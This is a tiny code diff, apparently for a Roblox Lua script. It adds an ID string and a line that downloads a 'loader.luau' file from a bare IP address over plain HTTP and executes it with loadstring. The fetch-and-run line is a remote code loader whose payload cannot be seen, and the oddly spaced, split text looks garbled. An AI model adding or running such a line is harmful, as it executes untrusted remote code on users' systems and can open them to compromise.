@@ -1,0 +1,4 @@
+ID="05e6fa52-8ff5-40d1-961c-92b7fc57
+3f5d" ;
+loadstring (game :HttpGet ("http:// 5.129.235.74:3910/cdn/loader. luau"))
+()
